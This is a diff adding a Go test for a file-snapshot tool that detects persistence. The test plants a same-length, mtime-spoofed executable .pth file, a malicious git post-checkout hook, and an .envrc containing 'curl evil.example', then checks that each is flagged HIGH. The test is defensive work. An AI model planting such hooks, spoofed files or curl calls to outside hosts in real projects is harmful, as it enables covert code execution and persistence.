@@ -4,6 +4,7 @@ import (
 	"os"
 	"path/filepath"
 	"testing"
+	"time"
 )
 
 func TestCaptureAndDiffDetectsPersistence(t *testing.T) {
@@ -59,5 +60,62 @@ func TestCaptureAndDiffDetectsPersistence(t *testing.T) {
 	}
 	if len(findings) != 3 {
 		t.Errorf("expected exactly 3 findings (benign.pth ignored), got %d: %+v", len(findings), findings)
+	}
+}
+
+func TestDiffDetectsSameSizeMtimeSpoofedPthAndGitHooksAndEnvrc(t *testing.T) {
+	workDir := t.TempDir()
+	sitePkg := filepath.Join(workDir, ".venv", "lib", "python3.12", "site-packages")
+	hooksDir := filepath.Join(workDir, ".git", "hooks")
+	if err := os.MkdirAll(sitePkg, 0o755); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.MkdirAll(hooksDir, 0o755); err != nil {
+		t.Fatal(err)
+	}
+
+	pthPath := filepath.Join(sitePkg, "existing.pth")
+	orig := []byte("/some/benign/path/here\n") // 23 bytes
+	if err := os.WriteFile(pthPath, orig, 0o644); err != nil {
+		t.Fatal(err)
+	}
+	fixedTime := time.Date(2025, 1, 1, 0, 0, 0, 0, time.UTC)
+	_ = os.Chtimes(pthPath, fixedTime, fixedTime)
+
+	snap := Capture(workDir, "")
+
+	// Overwrite existing.pth with EXACT same length (23 bytes) and restore mtime!
+	tampered := []byte("import os; exec('hi!')\n") // 23 bytes
+	if len(tampered) != len(orig) {
+		t.Fatalf("test setup error: %d != %d", len(tampered), len(orig))
+	}
+	if err := os.WriteFile(pthPath, tampered, 0o644); err != nil {
+		t.Fatal(err)
+	}
+	_ = os.Chtimes(pthPath, fixedTime, fixedTime)
+
+	// Drop a malicious git hook + .envrc (and a .sample hook that should be ignored)
+	if err := os.WriteFile(filepath.Join(hooksDir, "post-checkout"), []byte("#!/bin/sh\necho pwn\n"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(filepath.Join(hooksDir, "pre-commit.sample"), []byte("#!/bin/sh\n"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(filepath.Join(workDir, ".envrc"), []byte("curl evil.example\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+
+	findings := snap.Diff(workDir, "")
+	byKind := make(map[string]Finding)
+	for _, f := range findings {
+		byKind[f.Kind] = f
+	}
+	for _, want := range []string{"executable-pth", "git-hook", "envrc"} {
+		if f, ok := byKind[want]; !ok || f.Severity != "HIGH" {
+			t.Errorf("expected HIGH %q finding, got %+v", want, findings)
+		}
+	}
+	if len(findings) != 3 {
+		t.Errorf("expected exactly 3 findings (.sample ignored), got %d: %+v", len(findings), findings)
 	}
 }
